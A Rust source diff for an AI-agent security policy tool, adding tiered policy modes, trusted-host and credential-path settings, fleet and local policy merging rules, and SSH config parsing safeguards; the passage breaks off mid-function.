@@ -84,27 +84,165 @@ pub struct RepoProfile {
     pub skip_ask_commands: Vec<String>,
     #[serde(default)]
     pub allow_commands: Vec<String>,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub allowed_credential_paths: Vec<String>,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub trusted_hosts: Vec<String>,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub trusted_github_orgs: Vec<String>,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub struct ModePresetDefaults {
+    pub runtime_supervise: bool,
+    pub taint_all_mcp: bool,
+    pub ask_on_git_push: bool,
+    pub strict_shell: bool,
+    pub auto_sandbox_on_taint: bool,
+    pub non_interactive: bool,
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Default, Serialize, Deserialize)]
 #[serde(rename_all = "lowercase")]
 pub enum PolicyMode {
+    Audit,
+    Relaxed,
+    Standard,
+    Strict,
+    Lockdown,
     Taintd,
     #[default]
     Enforce,
     Confirm,
     Guard,
-    Audit,
 }
 
 impl PolicyMode {
     pub fn as_str(self) -> &'static str {
         match self {
+            PolicyMode::Audit => "audit",
+            PolicyMode::Relaxed => "relaxed",
+            PolicyMode::Standard => "standard",
+            PolicyMode::Strict => "strict",
+            PolicyMode::Lockdown => "lockdown",
             PolicyMode::Taintd => "taintd",
             PolicyMode::Enforce => "enforce",
             PolicyMode::Confirm => "confirm",
             PolicyMode::Guard => "guard",
-            PolicyMode::Audit => "audit",
+        }
+    }
+
+    pub fn strictness_rank(self) -> u8 {
+        match self {
+            PolicyMode::Audit => 0,
+            PolicyMode::Relaxed | PolicyMode::Confirm => 1,
+            PolicyMode::Standard | PolicyMode::Taintd => 2,
+            PolicyMode::Strict | PolicyMode::Enforce => 3,
+            PolicyMode::Lockdown | PolicyMode::Guard => 4,
+        }
+    }
+
+    pub fn is_v07_tier(self) -> bool {
+        matches!(
+            self,
+            PolicyMode::Audit
+                | PolicyMode::Relaxed
+                | PolicyMode::Standard
+                | PolicyMode::Strict
+                | PolicyMode::Lockdown
+        )
+    }
+
+    pub fn is_permission_authority(self) -> bool {
+        matches!(
+            self,
+            PolicyMode::Relaxed
+                | PolicyMode::Standard
+                | PolicyMode::Strict
+                | PolicyMode::Lockdown
+                | PolicyMode::Taintd
+        )
+    }
+
+    pub fn is_stateless_lockdown(self) -> bool {
+        matches!(self, PolicyMode::Lockdown | PolicyMode::Guard)
+    }
+
+    pub fn is_relaxed(self) -> bool {
+        self == PolicyMode::Relaxed
+    }
+
+    pub fn allows_implicit_cve_trust(self) -> bool {
+        matches!(
+            self,
+            PolicyMode::Audit
+                | PolicyMode::Relaxed
+                | PolicyMode::Standard
+                | PolicyMode::Taintd
+                | PolicyMode::Confirm
+        )
+    }
+
+    pub fn allows_inline_learn(self) -> bool {
+        matches!(
+            self,
+            PolicyMode::Relaxed | PolicyMode::Standard | PolicyMode::Taintd
+        )
+    }
+
+    pub fn preset_defaults(self) -> ModePresetDefaults {
+        match self {
+            PolicyMode::Audit => ModePresetDefaults {
+                runtime_supervise: false,
+                taint_all_mcp: true,
+                ask_on_git_push: false,
+                strict_shell: false,
+                auto_sandbox_on_taint: false,
+                non_interactive: false,
+            },
+            PolicyMode::Relaxed => ModePresetDefaults {
+                runtime_supervise: true,
+                taint_all_mcp: false,
+                ask_on_git_push: false,
+                strict_shell: false,
+                auto_sandbox_on_taint: false,
+                non_interactive: false,
+            },
+            PolicyMode::Standard => ModePresetDefaults {
+                runtime_supervise: true,
+                taint_all_mcp: true,
+                ask_on_git_push: true,
+                strict_shell: false,
+                auto_sandbox_on_taint: false,
+                non_interactive: false,
+            },
+            PolicyMode::Strict => ModePresetDefaults {
+                runtime_supervise: true,
+                taint_all_mcp: true,
+                ask_on_git_push: true,
+                strict_shell: true,
+                auto_sandbox_on_taint: true,
+                non_interactive: true,
+            },
+            PolicyMode::Lockdown => ModePresetDefaults {
+                runtime_supervise: true,
+                taint_all_mcp: true,
+                ask_on_git_push: true,
+                strict_shell: true,
+                auto_sandbox_on_taint: true,
+                non_interactive: false,
+            },
+            PolicyMode::Taintd
+            | PolicyMode::Enforce
+            | PolicyMode::Confirm
+            | PolicyMode::Guard => ModePresetDefaults {
+                runtime_supervise: true,
+                taint_all_mcp: true,
+                ask_on_git_push: true,
+                strict_shell: false,
+                auto_sandbox_on_taint: false,
+                non_interactive: false,
+            },
         }
     }
 }
@@ -119,6 +257,7 @@ pub enum GatePolicyMode {
 }
 
 #[derive(Debug, Clone, Serialize, Deserialize)]
+#[serde(from = "PolicyWire")]
 pub struct Policy {
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub mode: Option<PolicyMode>,
@@ -128,15 +267,15 @@ pub struct Policy {
     pub audit_only: bool,
     #[serde(default)]
     pub audit_omit_detail: bool,
-    #[serde(default = "default_true")]
+    #[serde(default)]
     pub taint_all_mcp: bool,
     #[serde(default)]
     pub strict_shell: bool,
     #[serde(default)]
     pub auto_sandbox_on_taint: bool,
-    #[serde(default = "default_true")]
+    #[serde(default)]
     pub runtime_supervise: bool,
-    #[serde(default = "default_true")]
+    #[serde(default)]
     pub ask_on_git_push: bool,
     #[serde(default)]
     pub untrusted_repos: Vec<String>,
@@ -148,6 +287,10 @@ pub struct Policy {
     pub blocked_mcp_prefixes: Vec<String>,
     #[serde(default = "default_allowed_hosts")]
     pub allowed_hosts: Vec<String>,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub trusted_hosts: Vec<String>,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub trusted_github_orgs: Vec<String>,
     #[serde(default)]
     pub allowed_gh_api_prefixes: Vec<String>,
     #[serde(default = "default_deny_commands")]
@@ -160,6 +303,8 @@ pub struct Policy {
     pub extra_taint_tools: Vec<String>,
     #[serde(default)]
     pub extra_credential_paths: Vec<String>,
+    #[serde(default)]
+    pub allowed_credential_paths: Vec<String>,
     #[serde(default)]
     pub extra_untrusted_paths: Vec<String>,
     #[serde(default, skip_serializing_if = "Vec::is_empty")]
@@ -179,6 +324,130 @@ pub struct Policy {
         skip_serializing_if = "is_default_auto_request_wait_secs"
     )]
     pub auto_request_wait_secs: u64,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub alignment_judge: Option<crate::provenance::AlignmentJudgeConfig>,
+}
+
+#[derive(Debug, Clone, Deserialize)]
+struct PolicyWire {
+    #[serde(default)]
+    mode: Option<PolicyMode>,
+    #[serde(default)]
+    gate_mode: Option<GatePolicyMode>,
+    #[serde(default)]
+    audit_only: bool,
+    #[serde(default)]
+    audit_omit_detail: bool,
+    #[serde(default)]
+    taint_all_mcp: Option<bool>,
+    #[serde(default)]
+    strict_shell: Option<bool>,
+    #[serde(default)]
+    auto_sandbox_on_taint: Option<bool>,
+    #[serde(default)]
+    runtime_supervise: Option<bool>,
+    #[serde(default)]
+    ask_on_git_push: Option<bool>,
+    #[serde(default)]
+    untrusted_repos: Vec<String>,
+    #[serde(default)]
+    repo_profiles: BTreeMap<String, RepoProfile>,
+    #[serde(default)]
+    trusted_mcp_prefixes: Vec<String>,
+    #[serde(default)]
+    blocked_mcp_prefixes: Vec<String>,
+    #[serde(default = "default_allowed_hosts")]
+    allowed_hosts: Vec<String>,
+    #[serde(default)]
+    trusted_hosts: Vec<String>,
+    #[serde(default)]
+    trusted_github_orgs: Vec<String>,
+    #[serde(default)]
+    allowed_gh_api_prefixes: Vec<String>,
+    #[serde(default = "default_deny_commands")]
+    deny_commands: Vec<String>,
+    #[serde(default = "default_ask_commands")]
+    ask_commands: Vec<String>,
+    #[serde(default = "default_allow_commands")]
+    allow_commands: Vec<String>,
+    #[serde(default)]
+    extra_taint_tools: Vec<String>,
+    #[serde(default)]
+    extra_credential_paths: Vec<String>,
+    #[serde(default)]
+    allowed_credential_paths: Vec<String>,
+    #[serde(default)]
+    extra_untrusted_paths: Vec<String>,
+    #[serde(default)]
+    grants: Vec<crate::grants::Grant>,
+    #[serde(default)]
+    managed_paths: Vec<String>,
+    #[serde(default)]
+    managed_remotes: Vec<String>,
+    #[serde(default)]
+    lock_local_policy: bool,
+    #[serde(default)]
+    non_interactive: Option<bool>,
+    #[serde(default)]
+    auto_request_on_block: bool,
+    #[serde(default = "default_auto_request_wait_secs")]
+    auto_request_wait_secs: u64,
+    #[serde(default)]
+    alignment_judge: Option<crate::provenance::AlignmentJudgeConfig>,
+}
+
+impl From<PolicyWire> for Policy {
+    fn from(w: PolicyWire) -> Self {
+        let eff_mode = if w.audit_only {
+            PolicyMode::Audit
+        } else {
+            w.mode.unwrap_or(PolicyMode::Enforce)
+        };
+        let preset = if w.mode == Some(PolicyMode::Audit) && !w.audit_only {
+            PolicyMode::Audit.preset_defaults()
+        } else if w.audit_only && w.mode.is_none() {
+            // Legacy `{"audit_only": true}` without `"mode"`: preserve classic boolean defaults.
+            PolicyMode::Enforce.preset_defaults()
+        } else {
+            eff_mode.preset_defaults()
+        };
+        Self {
+            mode: w.mode,
+            gate_mode: w.gate_mode,
+            audit_only: w.audit_only || w.mode == Some(PolicyMode::Audit),
+            audit_omit_detail: w.audit_omit_detail,
+            taint_all_mcp: w.taint_all_mcp.unwrap_or(preset.taint_all_mcp),
+            strict_shell: w.strict_shell.unwrap_or(preset.strict_shell),
+            auto_sandbox_on_taint: w
+                .auto_sandbox_on_taint
+                .unwrap_or(preset.auto_sandbox_on_taint),
+            runtime_supervise: w.runtime_supervise.unwrap_or(preset.runtime_supervise),
+            ask_on_git_push: w.ask_on_git_push.unwrap_or(preset.ask_on_git_push),
+            untrusted_repos: w.untrusted_repos,
+            repo_profiles: w.repo_profiles,
+            trusted_mcp_prefixes: w.trusted_mcp_prefixes,
+            blocked_mcp_prefixes: w.blocked_mcp_prefixes,
+            allowed_hosts: w.allowed_hosts,
+            trusted_hosts: w.trusted_hosts,
+            trusted_github_orgs: w.trusted_github_orgs,
+            allowed_gh_api_prefixes: w.allowed_gh_api_prefixes,
+            deny_commands: w.deny_commands,
+            ask_commands: w.ask_commands,
+            allow_commands: w.allow_commands,
+            extra_taint_tools: w.extra_taint_tools,
+            extra_credential_paths: w.extra_credential_paths,
+            allowed_credential_paths: w.allowed_credential_paths,
+            extra_untrusted_paths: w.extra_untrusted_paths,
+            grants: w.grants,
+            managed_paths: w.managed_paths,
+            managed_remotes: w.managed_remotes,
+            lock_local_policy: w.lock_local_policy,
+            non_interactive: w.non_interactive.unwrap_or(preset.non_interactive),
+            auto_request_on_block: w.auto_request_on_block,
+            auto_request_wait_secs: w.auto_request_wait_secs,
+            alignment_judge: w.alignment_judge,
+        }
+    }
 }
 
 fn default_auto_request_wait_secs() -> u64 {
@@ -187,10 +456,6 @@ fn default_auto_request_wait_secs() -> u64 {
 
 fn is_default_auto_request_wait_secs(v: &u64) -> bool {
     *v == 4
-}
-
-fn default_true() -> bool {
-    true
 }
 
 fn default_allowed_hosts() -> Vec<String> {
@@ -357,13 +622,19 @@ fn default_allow_commands() -> Vec<String> {
         "gh pr view",
         "gh pr list",
         "gh pr diff",
+        "gh pr checks",
         "gh issue view",
         "gh issue list",
+        "gh run list",
+        "gh run view",
         "gh auth status",
+        "cut",
+        "tr",
         "agent-taint status",
         "agent-taint review",
         "agent-taint discover",
         "agent-taint config",
+        "agent-taint doctor",
     ]
     .into_iter()
     .map(String::from)
@@ -387,12 +658,15 @@ impl Default for Policy {
             trusted_mcp_prefixes: Vec::new(),
             blocked_mcp_prefixes: Vec::new(),
             allowed_hosts: default_allowed_hosts(),
+            trusted_hosts: Vec::new(),
+            trusted_github_orgs: Vec::new(),
             allowed_gh_api_prefixes: Vec::new(),
             deny_commands: default_deny_commands(),
             ask_commands: default_ask_commands(),
             allow_commands: default_allow_commands(),
             extra_taint_tools: Vec::new(),
             extra_credential_paths: Vec::new(),
+            allowed_credential_paths: Vec::new(),
             extra_untrusted_paths: Vec::new(),
             grants: Vec::new(),
             managed_paths: Vec::new(),
@@ -401,6 +675,7 @@ impl Default for Policy {
             non_interactive: false,
             auto_request_on_block: false,
             auto_request_wait_secs: default_auto_request_wait_secs(),
+            alignment_judge: None,
         }
     }
 }
@@ -694,6 +969,92 @@ impl Policy {
         self.audit_only = mode == PolicyMode::Audit;
     }
 
+    pub fn set_mode_with_defaults(&mut self, mode: PolicyMode) {
+        self.set_mode(mode);
+        if mode.is_v07_tier() {
+            let d = mode.preset_defaults();
+            self.runtime_supervise = d.runtime_supervise;
+            self.taint_all_mcp = d.taint_all_mcp;
+            self.ask_on_git_push = d.ask_on_git_push;
+            self.strict_shell = d.strict_shell;
+            self.auto_sandbox_on_taint = d.auto_sandbox_on_taint;
+            self.non_interactive = d.non_interactive;
+        }
+    }
+
+    pub fn effective_runtime_supervise(&self) -> bool {
+        self.runtime_supervise
+    }
+
+    pub fn effective_taint_all_mcp(&self) -> bool {
+        self.taint_all_mcp
+    }
+
+    pub fn effective_ask_on_git_push(&self) -> bool {
+        self.ask_on_git_push
+    }
+
+    pub fn effective_strict_shell(&self) -> bool {
+        self.strict_shell
+    }
+
+    pub fn effective_auto_sandbox_on_taint(&self) -> bool {
+        self.auto_sandbox_on_taint
+    }
+
+    pub fn effective_non_interactive(&self) -> bool {
+        self.non_interactive
+    }
+
+    pub fn builtin_trusted_cve_hosts() -> &'static [&'static str] {
+        &[
+            "nvd.nist.gov",
+            "services.nvd.nist.gov",
+            "cve.org",
+            "cveawg.mitre.org",
+            "osv.dev",
+            "api.osv.dev",
+        ]
+    }
+
+    pub fn effective_trusted_hosts(&self) -> Vec<String> {
+        let mut out = self.trusted_hosts.clone();
+        let mode = self.effective_mode();
+        if mode.allows_implicit_cve_trust() {
+            for &h in Self::builtin_trusted_cve_hosts() {
+                if !out.iter().any(|x| x.eq_ignore_ascii_case(h)) {
+                    out.push(h.to_string());
+                }
+            }
+        }
+        if matches!(
+            mode,
+            PolicyMode::Audit
+                | PolicyMode::Relaxed
+                | PolicyMode::Standard
+                | PolicyMode::Confirm
+        ) {
+            for raw in &self.allowed_hosts {
+                if allowed_host_pattern_is_single_tenant_trustable(raw)
+                    && !out.iter().any(|x| x.eq_ignore_ascii_case(raw))
+                {
+                    out.push(raw.clone());
+                }
+            }
+        }
+        out
+    }
+
+    pub fn all_allowed_egress_hosts(&self) -> Vec<String> {
+        let mut out = self.allowed_hosts.clone();
+        for h in self.effective_trusted_hosts() {
+            if !out.iter().any(|x| x.eq_ignore_ascii_case(&h)) {
+                out.push(h);
+            }
+        }
+        out
+    }
+
     pub fn has_managed_scope(&self) -> bool {
         !self.managed_paths.is_empty() || !self.managed_remotes.is_empty()
     }
@@ -747,11 +1108,17 @@ impl Policy {
                 if profile.deny_network {
                     network_denied = true;
                     eff.allowed_hosts.clear();
+                    eff.trusted_hosts.clear();
                     eff.allowed_gh_api_prefixes.clear();
                 } else if !network_denied {
                     for h in &profile.allowed_hosts {
                         if !eff.allowed_hosts.iter().any(|x| x.eq_ignore_ascii_case(h)) {
                             eff.allowed_hosts.push(h.clone());
+                        }
+                    }
+                    for h in &profile.trusted_hosts {
+                        if !eff.trusted_hosts.iter().any(|x| x.eq_ignore_ascii_case(h)) {
+                            eff.trusted_hosts.push(h.clone());
                         }
                     }
                     for p in &profile.allowed_gh_api_prefixes {
@@ -762,6 +1129,15 @@ impl Policy {
                         {
                             eff.allowed_gh_api_prefixes.push(p.clone());
                         }
+                    }
+                }
+                for org in &profile.trusted_github_orgs {
+                    if !eff
+                        .trusted_github_orgs
+                        .iter()
+                        .any(|x| x.eq_ignore_ascii_case(org))
+                    {
+                        eff.trusted_github_orgs.push(org.clone());
                     }
                 }
                 for m in &profile.trusted_mcp_prefixes {
@@ -805,9 +1181,19 @@ impl Policy {
                         eff.allow_commands.push(c.clone());
                     }
                 }
+                for p in &profile.allowed_credential_paths {
+                    if !eff
+                        .allowed_credential_paths
+                        .iter()
+                        .any(|x| x.eq_ignore_ascii_case(p))
+                    {
+                        eff.allowed_credential_paths.push(p.clone());
+                    }
+                }
             }
             if network_denied {
                 eff.allowed_hosts.clear();
+                eff.trusted_hosts.clear();
                 eff.allowed_gh_api_prefixes.clear();
             }
             owned_eff = Some(eff);
@@ -879,6 +1265,10 @@ pub fn merge_policy_json(base: &Value, overlay: &Value) -> Value {
         (Value::Object(b_map), Value::Object(o_map)) => {
             let mut merged = b_map.clone();
             for (k, o_val) in o_map {
+                if o_val.is_null() {
+                    merged.remove(k);
+                    continue;
+                }
                 let next = match merged.get(k) {
                     Some(b_val) => merge_policy_json(b_val, o_val),
                     None => o_val.clone(),
@@ -918,11 +1308,57 @@ pub fn merge_policy_json(base: &Value, overlay: &Value) -> Value {
     }
 }
 
+fn prepend_missing_defaults(arr: &mut Vec<Value>, defaults: Vec<String>) {
+    let mut combined: Vec<Value> = Vec::with_capacity(defaults.len() + arr.len());
+    for d in defaults {
+        if !arr
+            .iter()
+            .any(|v| v.as_str().is_some_and(|s| s.trim().eq_ignore_ascii_case(&d)))
+        {
+            combined.push(Value::String(d));
+        }
+    }
+    combined.append(arr);
+    *arr = combined;
+}
+
+/// Cloud policies and overlays specify *additions* (e.g. `"allow_commands": ["gh pr review"]` or
+/// `"allowed_hosts": ["api.github.com"]`). Expand them over built-in safe baselines so a cloud
+/// profile never accidentally wipes out `ls`/`git status` or `localhost`/`127.0.0.1`.
+fn expand_fleet_additive_defaults(val: &mut Value) {
+    let Some(obj) = val.as_object_mut() else {
+        return;
+    };
+    if let Some(Value::Array(arr)) = obj.get_mut("allow_commands") {
+        prepend_missing_defaults(arr, default_allow_commands());
+    }
+    if let Some(Value::Array(arr)) = obj.get_mut("deny_commands") {
+        prepend_missing_defaults(arr, default_deny_commands());
+    }
+    if let Some(Value::Array(arr)) = obj.get_mut("allowed_hosts")
+        && !arr.is_empty()
+    {
+        prepend_missing_defaults(arr, default_allowed_hosts());
+    }
+}
+
 pub(crate) fn load_policy_raw(path: &Path) -> Result<Policy> {
     if !path.exists() {
         return Ok(Policy::default());
     }
     let bytes = fs::read(path).with_context(|| format!("reading {}", path.display()))?;
+    let is_fleet = path
+        .file_name()
+        .and_then(|s| s.to_str())
+        .is_some_and(|n| n == "fleet-policy.json");
+    if is_fleet {
+        let mut v: Value =
+            serde_json::from_slice(&bytes).with_context(|| format!("parsing {}", path.display()))?;
+        expand_fleet_additive_defaults(&mut v);
+        let p: Policy =
+            serde_json::from_value(v).with_context(|| format!("parsing {}", path.display()))?;
+        return Ok(p);
+    }
     let p: Policy =
         serde_json::from_slice(&bytes).with_context(|| format!("parsing {}", path.display()))?;
     Ok(p)
@@ -951,60 +1387,80 @@ pub fn load_policy(path: &Path) -> Result<Policy> {
     }
     let has_local = path.exists();
 
-    match (has_fleet, has_local) {
-        (false, false) => Ok(Policy::default()),
-        (false, true) => load_policy_raw(path),
-        (true, false) => load_policy_raw(&fleet_path),
+    let mut pol = match (has_fleet, has_local) {
+        (false, false) => Policy::default(),
+        (false, true) => load_policy_raw(path)?,
+        (true, false) => load_policy_raw(&fleet_path)?,
         (true, true) => {
             let fleet_bytes = fs::read(&fleet_path)
                 .with_context(|| format!("reading {}", fleet_path.display()))?;
-            let fleet_val: Value = serde_json::from_slice(&fleet_bytes)
+            let mut fleet_val: Value = serde_json::from_slice(&fleet_bytes)
                 .with_context(|| format!("parsing {}", fleet_path.display()))?;
+            expand_fleet_additive_defaults(&mut fleet_val);
             let local_bytes =
                 fs::read(path).with_context(|| format!("reading {}", path.display()))?;
             let local_val: Value = serde_json::from_slice(&local_bytes)
                 .with_context(|| format!("parsing {}", path.display()))?;
-    let fleet: Policy = serde_json::from_value(fleet_val.clone())
-        .with_context(|| format!("parsing {}", fleet_path.display()))?;
-    if fleet.lock_local_policy {
-        return Ok(fleet);
-    }
-    let merged = merge_policy_json(&fleet_val, &local_val);
-    let mut p: Policy = serde_json::from_value(merged).with_context(|| {
-        format!(
-            "merging {} with {}",
-            fleet_path.display(),
-            path.display()
-        )
-    })?;
-    apply_fleet_floor(&mut p, &fleet);
-    Ok(p)
+            let fleet: Policy = serde_json::from_value(fleet_val.clone())
+                .with_context(|| format!("parsing {}", fleet_path.display()))?;
+            if fleet.lock_local_policy {
+                fleet
+            } else {
+                merge_workstation_unlocked_fleet_policy(&fleet_val, &local_val).with_context(
+                    || {
+                        format!(
+                            "merging {} with {}",
+                            fleet_path.display(),
+                            path.display()
+                        )
+                    },
+                )?
+            }
         }
-    }
+    };
+    maybe_merge_trusted_home_ssh_hosts(&mut pol, path, None);
+    Ok(pol)
 }
 
-fn apply_fleet_floor(merged: &mut Policy, fleet: &Policy) {
+fn apply_fleet_floor(
+    merged: &mut Policy,
+    fleet: &Policy,
+    fleet_has_explicit_ask_commands: bool,
+    fleet_explicit_ask_on_git_push: Option<bool>,
+    fleet_explicit_taint_all_mcp: Option<bool>,
+) {
     let fleet_mode = fleet.effective_mode();
     let local_mode = merged.effective_mode();
-    let floored_mode = match fleet_mode {
-        PolicyMode::Taintd => PolicyMode::Taintd,
-        PolicyMode::Enforce => match local_mode {
+    let floored_mode = if (fleet_mode != PolicyMode::Audit && fleet_mode.is_v07_tier())
+        || (local_mode != PolicyMode::Audit && local_mode.is_v07_tier())
+    {
+        if fleet_mode.strictness_rank() > local_mode.strictness_rank() {
+            fleet_mode
+        } else {
+            local_mode
+        }
+    } else {
+        match fleet_mode {
             PolicyMode::Taintd => PolicyMode::Taintd,
-            _ => PolicyMode::Enforce,
-        },
-        PolicyMode::Guard => match local_mode {
-            PolicyMode::Taintd => PolicyMode::Taintd,
-            PolicyMode::Enforce => PolicyMode::Enforce,
-            _ => PolicyMode::Guard,
-        },
-        PolicyMode::Confirm => match local_mode {
-            PolicyMode::Audit => PolicyMode::Confirm,
-            // Guard is stateless (skips tainted WebFetch/subagent gating), so combining fleet Confirm
-            // with local Guard upgrades to their common upper bound: Enforce.
-            PolicyMode::Guard => PolicyMode::Enforce,
+            PolicyMode::Enforce => match local_mode {
+                PolicyMode::Taintd => PolicyMode::Taintd,
+                _ => PolicyMode::Enforce,
+            },
+            PolicyMode::Guard => match local_mode {
+                PolicyMode::Taintd => PolicyMode::Taintd,
+                PolicyMode::Enforce => PolicyMode::Enforce,
+                _ => PolicyMode::Guard,
+            },
+            PolicyMode::Confirm => match local_mode {
+                PolicyMode::Audit => PolicyMode::Confirm,
+                // Guard is stateless (skips tainted WebFetch/subagent gating), so combining fleet Confirm
+                // with local Guard upgrades to their common upper bound: Enforce.
+                PolicyMode::Guard => PolicyMode::Enforce,
+                other => other,
+            },
+            PolicyMode::Audit => local_mode,
             other => other,
-        },
-        PolicyMode::Audit => local_mode,
+        }
     };
     if fleet.mode.is_some() || merged.mode.is_some() {
         merged.set_mode(floored_mode);
@@ -1014,15 +1470,25 @@ fn apply_fleet_floor(merged: &mut Policy, fleet: &Policy) {
     merged.strict_shell = merged.strict_shell || fleet.strict_shell;
     merged.auto_sandbox_on_taint = merged.auto_sandbox_on_taint || fleet.auto_sandbox_on_taint;
     merged.runtime_supervise = merged.runtime_supervise || fleet.runtime_supervise;
-    merged.taint_all_mcp = merged.taint_all_mcp || fleet.taint_all_mcp;
+    merged.taint_all_mcp = match fleet_explicit_taint_all_mcp {
+        Some(v) => v,
+        None => {
+            if fleet_mode.strictness_rank() >= PolicyMode::Standard.strictness_rank() {
+                merged.taint_all_mcp || fleet.taint_all_mcp
+            } else {
+                merged.taint_all_mcp
+            }
+        }
+    };
     merged.audit_omit_detail = merged.audit_omit_detail || fleet.audit_omit_detail;
     merged.non_interactive |= fleet.non_interactive;
     merged.auto_request_on_block |= fleet.auto_request_on_block;
     if fleet.auto_request_on_block {
         merged.auto_request_wait_secs = fleet.auto_request_wait_secs.clamp(1, 15);
     }
-    // `false` here means "deny instead of ask", the stricter of the two.
-    merged.ask_on_git_push = merged.ask_on_git_push && fleet.ask_on_git_push;
+    if let Some(fleet_ask_push) = fleet_explicit_ask_on_git_push {
+        merged.ask_on_git_push = fleet_ask_push;
+    }
 
     for (repo, profile) in merged.repo_profiles.iter_mut() {
         let repo_expanded = expand_tilde_path(repo);
@@ -1066,6 +1532,7 @@ fn apply_fleet_floor(merged: &mut Policy, fleet: &Policy) {
         if fleet_deny_net {
             profile.deny_network = true;
             profile.allowed_hosts.clear();
+            profile.trusted_hosts.clear();
             profile.allowed_gh_api_prefixes.clear();
         }
         let mut fleet_strict = fleet.strict_shell;
@@ -1088,16 +1555,56 @@ fn apply_fleet_floor(merged: &mut Policy, fleet: &Policy) {
             if fleet_explicitly_skips {
                 return true;
             }
-            let mandated_globally = fleet
-                .ask_commands
-                .iter()
-                .any(|a| a.eq_ignore_ascii_case(cmd));
+            let mandated_globally = fleet_has_explicit_ask_commands
+                && fleet
+                    .ask_commands
+                    .iter()
+                    .any(|a| a.eq_ignore_ascii_case(cmd));
             let mandated_in_repo = covering.iter().any(|(_, fp)| {
                 fp.ask_commands
                     .iter()
                     .any(|a| a.eq_ignore_ascii_case(cmd))
             });
             !(mandated_globally || mandated_in_repo)
+        });
+
+        // Local `allowed_credential_paths` cannot exempt a credential pattern explicitly mandated by fleet `extra_credential_paths`.
+        if !fleet.extra_credential_paths.is_empty() {
+            profile.allowed_credential_paths.retain(|ex| {
+                let fleet_allows = fleet
+                    .allowed_credential_paths
+                    .iter()
+                    .any(|f| f.eq_ignore_ascii_case(ex))
+                    || covering.iter().any(|(_, fp)| {
+                        fp.allowed_credential_paths
+                            .iter()
+                            .any(|f| f.eq_ignore_ascii_case(ex))
+                    });
+                if fleet_allows {
+                    return true;
+                }
+                let ex_l = ex.to_ascii_lowercase();
+                !fleet.extra_credential_paths.iter().any(|fc| {
+                    let fcl = fc.to_ascii_lowercase();
+                    !fcl.is_empty() && ex_l.contains(&fcl)
+                })
+            });
+        }
+    }
+    if !fleet.extra_credential_paths.is_empty() {
+        merged.allowed_credential_paths.retain(|ex| {
+            if fleet
+                .allowed_credential_paths
+                .iter()
+                .any(|f| f.eq_ignore_ascii_case(ex))
+            {
+                return true;
+            }
+            let ex_l = ex.to_ascii_lowercase();
+            !fleet.extra_credential_paths.iter().any(|fc| {
+                let fcl = fc.to_ascii_lowercase();
+                !fcl.is_empty() && ex_l.contains(&fcl)
+            })
         });
     }
     merged.managed_paths = fleet.managed_paths.clone();
@@ -1452,7 +1959,605 @@ pub struct ResolvedPolicy {
     pub escalated_from_path: bool,
 }
 
+fn ssh_config_file_is_safe(path: &Path, ssh_root_canon: &Path) -> Option<PathBuf> {
+    let sym = fs::symlink_metadata(path).ok()?;
+    let canon = if sym.file_type().is_symlink() {
+        fs::canonicalize(path).ok()?
+    } else {
+        fs::canonicalize(path).unwrap_or_else(|_| path.to_path_buf())
+    };
+    let meta = fs::metadata(&canon).ok()?;
+    if !meta.is_file() || meta.len() > 262_144 {
+        return None;
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::MetadataExt;
+        let my_euid = unsafe { libc::geteuid() };
+        if (meta.mode() & 0o022) != 0 || (meta.uid() != my_euid && meta.uid() != 0) {
+            return None;
+        }
+    }
+    if !canon.starts_with(ssh_root_canon) && !canon.starts_with("/etc/ssh") {
+        if let Ok(home) = crate::state::trusted_home_dir() {
+            let home_canon = fs::canonicalize(&home).unwrap_or(home);
+            if !canon.starts_with(&home_canon) {
+                return None;
+            }
+        } else {
+            return None;
+        }
+    }
+    Some(canon)
+}
+
+fn push_ssh_config_host_token(raw_tok: &str, strip_user_port: bool, out: &mut Vec<String>) {
+    let trimmed = raw_tok
+        .trim()
+        .trim_matches(|c| c == '"' || c == '\'')
+        .trim();
+    if trimmed.is_empty()
+        || trimmed.eq_ignore_ascii_case("none")
+        || trimmed.contains(['*', '?', '!', '%', '/', '\\'])
+    {
+        return;
+    }
+    let after_user = if strip_user_port {
+        trimmed
+            .rsplit_once('@')
+            .map(|(_, h)| h)
+            .unwrap_or(trimmed)
+    } else {
+        trimmed
+    };
+    let host_part = if strip_user_port {
+        if let Some(rest) = after_user.strip_prefix('[') {
+            rest.split_once(']').map(|(h, _)| h).unwrap_or(after_user)
+        } else if after_user.matches(':').count() == 1 {
+            after_user.split_once(':').map(|(h, _)| h).unwrap_or(after_user)
+        } else {
+            after_user
+        }
+    } else {
+        after_user.trim_matches(|c| c == '[' || c == ']')
+    };
+    let lower = host_part.trim().trim_end_matches('.').to_ascii_lowercase();
+    if lower.is_empty() || !is_valid_host(&lower) {
+        return;
+    }
+    if !out.iter().any(|h| h.eq_ignore_ascii_case(&lower)) {
+        out.push(lower);
+    }
+}
+
+fn expand_ssh_include_pattern(ssh_dir: &Path, pat: &str) -> Vec<PathBuf> {
+    let cleaned = pat.trim().trim_matches(|c| c == '"' || c == '\'');
+    if cleaned.is_empty() {
+        return Vec::new();
+    }
+    let resolved = if let Some(rest) = cleaned.strip_prefix("~/.ssh/") {
+        ssh_dir.join(rest)
+    } else if cleaned.starts_with("~/") {
+        if let Some(home) = ssh_dir.parent() {
+            home.join(&cleaned[2..])
+        } else {
+            return Vec::new();
+        }
+    } else if Path::new(cleaned).is_absolute() {
+        PathBuf::from(cleaned)
+    } else {
+        ssh_dir.join(cleaned)
+    };
+    let file_pat = resolved
+        .file_name()
+        .and_then(|s| s.to_str())
+        .unwrap_or("");
+    if !file_pat.contains('*') && !file_pat.contains('?') {
+        return vec![resolved];
+    }
+    let Some(parent) = resolved.parent() else {
+        return Vec::new();
+    };
+    let Ok(entries) = fs::read_dir(parent) else {
+        return Vec::new();
+    };
+    let pat_lower = file_pat.to_ascii_lowercase();
+    let mut matches: Vec<PathBuf> = entries
+        .flatten()
+        .map(|e| e.path())
+        .filter(|p| {
+            p.file_name()
+                .and_then(|n| n.to_str())
